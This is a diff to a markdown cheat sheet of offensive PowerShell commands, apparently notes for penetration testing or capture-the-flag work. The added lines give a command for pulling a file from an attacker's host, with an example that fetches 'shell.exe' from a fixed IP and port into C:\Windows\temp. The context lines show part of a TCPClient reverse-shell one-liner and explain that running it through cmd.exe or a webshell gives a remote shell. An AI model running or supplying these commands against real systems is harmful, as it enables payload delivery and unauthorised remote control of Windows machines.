@@ -5,10 +5,19 @@
 - [Download something](#download-something)
 - [Reverse Shell](#reverse-shell)
 - [See Also](#see-also)
+- [Get the process information](#get-the-process-information)
 
 ## Download something
 
-    Invoke-WebRequest -uri <LOCAL-IP>/socat.exe -outfile C:\\Windows\temp\socat.exe
+```commandline
+powershell -c "Invoke-WebRequest -uri 'http://<LOCAL-IP>:<PORT>/SOME_FILE' -outfile 'C:\Windows\temp\SOME_FILE'"
+```
+
+For example:
+
+```commandline
+powershell -c "Invoke-WebRequest -uri 'http://10.8.208.30:8000/shell.exe' -outfile 'C:\Windows\temp\shell.exe'"
+```
 
 ## Reverse shell
 
@@ -21,6 +30,10 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('<ip>',<port>);
 ```
 
 In order to use this, we need to replace "<IP>" and "<port>" with an appropriate IP and choice of port. It can then be copied into a cmd.exe shell (or another method of executing commands on a Windows server, such as a webshell) and executed, resulting in a reverse shell.
+
+## Get the process information
+
+    Get-Process
 
 ## See Also
 
